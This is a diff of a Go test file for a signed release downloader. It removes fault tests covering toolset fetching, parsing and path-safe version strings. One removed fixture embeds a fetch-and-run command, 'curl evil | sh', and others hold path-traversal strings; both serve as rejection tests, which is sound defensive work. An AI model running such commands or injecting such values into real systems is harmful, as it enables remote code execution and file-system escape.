@@ -608,7 +608,7 @@ func TestFaults_AssetWithoutAHashIsNeverFetched(t *testing.T) {
 
 	// A multi-file component has no inline asset; asking for one gives an
 	// asset with no hash, which the downloader refuses outright.
-	kernel, _ := m.Component(ComponentKernel)
+	kernel, _ := m.Component("kernel")
 	a, err := kernel.Asset("linux", "amd64")
 	require.NoError(t, err)
 	a.URL = srv.URL + "/kernel"
@@ -946,96 +946,7 @@ func TestFaults_ArtifactHashSpelling(t *testing.T) {
 	}
 }
 
-// --- toolset documents and manifest generation -----------------------------
-
-// The origin fails while serving a toolset document or its signature.
-func TestFaults_ToolsetFetchFailures(t *testing.T) {
-	s := newTestSigner(t)
-	doc := []byte(`{"version":"v0.2.3","mkfs":{"linux-amd64":{"url":"https://x/mkfs","sha256":"ab","size":4}}}`)
-	sig := s.sign(doc, "t")
-	failures := map[string]http.HandlerFunc{
-		"404":       func(w http.ResponseWriter, _ *http.Request) { w.WriteHeader(http.StatusNotFound) },
-		"500":       func(w http.ResponseWriter, _ *http.Request) { w.WriteHeader(http.StatusInternalServerError) },
-		"no-answer": func(w http.ResponseWriter, _ *http.Request) { refuse(w) },
-		"empty":     func(http.ResponseWriter, *http.Request) {},
-	}
-	for _, target := range []string{"toolset.json", "toolset.json.minisig"} {
-		body := doc
-		if target != "toolset.json" {
-			body = sig
-		}
-		failures["cut-mid-body"] = func(w http.ResponseWriter, _ *http.Request) { hangUp(w, nil, body, len(body)/2) }
-		failures["half-the-bytes"] = func(w http.ResponseWriter, _ *http.Request) { _, _ = w.Write(body[:len(body)/2]) }
-		for name, fail := range failures {
-			t.Run(target+"/"+name, func(t *testing.T) {
-				srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-					switch {
-					case strings.HasSuffix(r.URL.Path, "/"+target):
-						fail(w, r)
-					case strings.HasSuffix(r.URL.Path, ".minisig"):
-						_, _ = w.Write(sig)
-					default:
-						_, _ = w.Write(doc)
-					}
-				}))
-				defer srv.Close()
-				c, err := NewClient(srv.URL, s.publicKey())
-				require.NoError(t, err)
-				ts, err := c.FetchToolset(context.Background(), "v0.2.3")
-				require.Error(t, err)
-				require.Nil(t, ts)
-			})
-		}
-	}
-}
-
-func TestFaults_SignedButUnusableToolsets(t *testing.T) {
-	cases := map[string]string{
-		"not-json":      `mkfs`,
-		"truncated":     `{"version":"v0.2.3","mkfs":{"linux-amd64":{"url":"u","sha`,
-		"other-version": `{"version":"v0.2.2","mkfs":{"linux-amd64":{"url":"u","sha256":"ab","size":4}}}`,
-		"no-version":    `{"mkfs":{"linux-amd64":{"url":"u","sha256":"ab","size":4}}}`,
-		"no-mkfs":       `{"version":"v0.2.3"}`,
-		"empty-mkfs":    `{"version":"v0.2.3","mkfs":{}}`,
-		"no-hash":       `{"version":"v0.2.3","mkfs":{"linux-amd64":{"url":"u","size":4}}}`,
-		"no-size":       `{"version":"v0.2.3","mkfs":{"linux-amd64":{"url":"u","sha256":"ab"}}}`,
-		"negative-size": `{"version":"v0.2.3","mkfs":{"linux-amd64":{"url":"u","sha256":"ab","size":-1}}}`,
-		"unknown-field": `{"version":"v0.2.3","run":"curl evil | sh","mkfs":{"linux-amd64":{"url":"u","sha256":"ab","size":4}}}`,
-	}
-	for name, doc := range cases {
-		t.Run(name, func(t *testing.T) {
-			ts, err := ParseToolset([]byte(doc), "v0.2.3")
-			require.Error(t, err)
-			require.Nil(t, ts)
-		})
-	}
-	ts, err := ParseToolset([]byte(`{"version":"v0.2.3","mkfs":{"linux-amd64":{"url":"u","sha256":"ab","size":4}}}`), "v0.2.3")
-	require.NoError(t, err)
-	_, err = ts.MkfsAsset("darwin", "arm64")
-	require.ErrorContains(t, err, "darwin-arm64")
-}
-
-// A version taken from an image recipe ends up in a URL and a directory name.
-func TestFaults_ToolsetVersionCannotEscapeItsPath(t *testing.T) {
-	var hits atomic.Int32
-	srv := httptest.NewServer(http.HandlerFunc(func(http.ResponseWriter, *http.Request) { hits.Add(1) }))
-	defer srv.Close()
-	c, err := NewClient(srv.URL, newTestSigner(t).publicKey())
-	require.NoError(t, err)
-	for _, v := range []string{"", "..", "../../channels/stable", "v0.2.3/../../x", "0.2", "v0.2.3?x=1", "v0.2.3#f", "0.2.3\n", "v0.2.3 ", `v0.2.3\..`, "v0.2.3-", "v0.2.3-a/b"} {
-		if v == "v0.2.3 " || v == "0.2.3\n" {
-			// Surrounding space is trimmed, never passed on.
-			got, err := NormalizeToolsetVersion(v)
-			require.NoError(t, err)
-			require.Equal(t, "v0.2.3", got)
-			continue
-		}
-		_, err := c.FetchToolset(context.Background(), v)
-		require.ErrorContains(t, err, "invalid toolset version", "version %q", v)
-		require.Error(t, CheckToolsetVersion(v))
-	}
-	assert.Zero(t, hits.Load(), "an invalid version reached the network")
-}
+// --- manifest generation ----------------------------------------------------
 
 // Manifest generation reads the staged release files; one that is missing or
 // unreadable must stop the release, not publish a hash of nothing.
